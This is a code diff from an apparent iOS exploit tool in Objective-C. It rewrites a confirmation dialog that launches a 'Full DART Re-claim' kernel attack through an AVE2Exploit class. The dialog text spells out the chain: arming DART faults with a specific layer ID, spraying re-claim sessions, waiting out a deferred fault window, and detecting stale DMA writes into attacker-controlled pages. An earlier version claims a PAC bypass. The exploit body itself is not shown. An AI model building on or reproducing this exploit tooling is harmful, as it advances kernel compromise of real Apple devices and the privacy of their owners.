@@ -318,22 +318,25 @@
 - (void)confirmDARTPrimitive {
     if (self.running) return;
     UIAlertController *alert = [UIAlertController
-        alertControllerWithTitle:@"💥 Full DART Primitive"
-        message:@"This runs the complete DART re-claim chain:\n\n"
-                @"1. Arm deferred fault (AlphaLayerID=255)\n"
-                @"2. Immediately spray to re-claim DVA slots\n"
-                @"3. Stale DMA writes into our controlled pages\n"
-                @"4. Bypasses PAC via DART hardware path\n\n"
-                @"⚠ HIGH RISK: Kernel panic likely within 90-160s "
-                @"if the re-claim doesn't fully capture the write.\n\n"
+        alertControllerWithTitle:@"💥 Full DART Re-claim"
+        message:@"Reworked DART re-claim with encode-side oracle:\n\n"
+                @"1. Arm 4 DART faults (keep sessions alive)\n"
+                @"2. Spray 32+ re-claim sessions\n"
+                @"3. Baseline encode-side oracle on all re-claim sessions\n"
+                @"4. WAIT 200 SECONDS for deferred fault window\n"
+                @"5. Re-encode and compare for DMA corruption\n\n"
+                @"Two outcomes:\n"
+                @"• Re-claim succeeds → no panic, DMA writes detected\n"
+                @"• Re-claim fails → kernel panic during wait\n\n"
+                @"⏱ This takes ~3.5 minutes. Keep screen on.\n\n"
                 @"Proceed?"
         preferredStyle:UIAlertControllerStyleAlert];
 
     [alert addAction:[UIAlertAction actionWithTitle:@"Cancel"
         style:UIAlertActionStyleCancel handler:nil]];
-    [alert addAction:[UIAlertAction actionWithTitle:@"Execute"
+    [alert addAction:[UIAlertAction actionWithTitle:@"Execute (3.5 min)"
         style:UIAlertActionStyleDestructive handler:^(UIAlertAction *a) {
-        [self runExploitAsync:@"Full DART Primitive" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
+        [self runExploitAsync:@"Full DART Re-claim" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
             return [AVE2Exploit executeDARTPrimitive:p reclaimSize:8];
         }];
     }]];
